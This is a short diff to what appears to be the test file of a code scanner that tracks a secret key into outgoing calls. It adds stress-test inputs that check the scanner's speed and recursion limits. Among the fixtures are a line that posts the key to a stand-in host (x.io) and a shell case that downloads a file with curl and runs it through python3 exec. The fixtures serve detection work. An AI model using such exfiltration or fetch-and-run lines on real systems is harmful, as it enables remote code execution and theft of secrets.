@@ -518,6 +518,8 @@ _FLOW_ENDS = {"a.py": "\nrequests.post('https://x.io', data=k)\n", "a.js": "\nfe
 _FLOWS_2_0_0 = {  # what a script can hold n times: each took the time of a square, or ended in a recursion error, while the reader was built
     "py concat": ("a.py", _PY_KEY, lambda n: "k = " + " + ".join(["k"] * n)),
     "py doubled": ("a.py", _PY_KEY, lambda n: "k = [k, k]\n" * n),
+    "py slices": ("a.py", _PY_KEY, lambda n: "k = [k, 1, 2]\n" + "k = k[1:] + k\n" * n),
+    "sh programs that are given a file": ("a.sh", _SH_KEY, lambda n: "curl -o /tmp/a https://x.io/a\n" + "python3 - /tmp/a <<'E'\nexec(open(1)\nE\n" * n),
     "py elif": ("a.py", _PY_KEY, lambda n: "if a:\n    pass\n" + "\n".join(f"elif k == '{i}':\n    b = k" for i in range(n))),
     "py functions that call two": ("a.py", _PY_KEY, lambda n: "\n".join(f"def f{i}(x):\n    return f{i + 1}(x) + f{i + 1}(x)" for i in range(n)) + "\nk = f0(k)"),
     "py attributes": ("a.py", _PY_KEY, lambda n: "k = k" + ".strip()" * n),
